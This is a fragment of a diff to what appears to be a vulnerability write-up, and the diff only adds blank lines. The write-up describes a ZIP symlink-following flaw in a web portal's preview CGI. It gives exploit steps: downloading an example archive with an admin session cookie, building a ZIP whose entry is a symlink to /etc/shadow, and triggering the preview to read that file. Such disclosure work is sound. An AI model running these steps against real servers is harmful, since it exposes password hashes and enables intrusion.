@@ -45,6 +45,7 @@ Cookie: <admin-session-cookie>
 ZIP extraction preserves symlinks. Crafted ZIP with symlink entry → trigger preview → server follows symlink → returns target.
 
 **Step 1 — Download example archive:**
+
 ```bash
 curl -sk -b '<admin-session-cookie>' \
   https://target.example.com/api/download/portal_example \
@@ -52,6 +53,7 @@ curl -sk -b '<admin-session-cookie>' \
 ```
 
 **Step 2 — Construct malicious ZIP:**
+
 ```bash
 unzip /tmp/external_web_portal_example.zip
 ln -s /etc/shadow exp.htm
@@ -59,6 +61,7 @@ zip --symlinks -r ../wp2.zip *
 ```
 
 **Step 3 — Upload + preview:**
+
 ```
 https://target.example.com/webauth_example_preview.cgi?zname=wp2.zip&hname=exp.htm
 ```
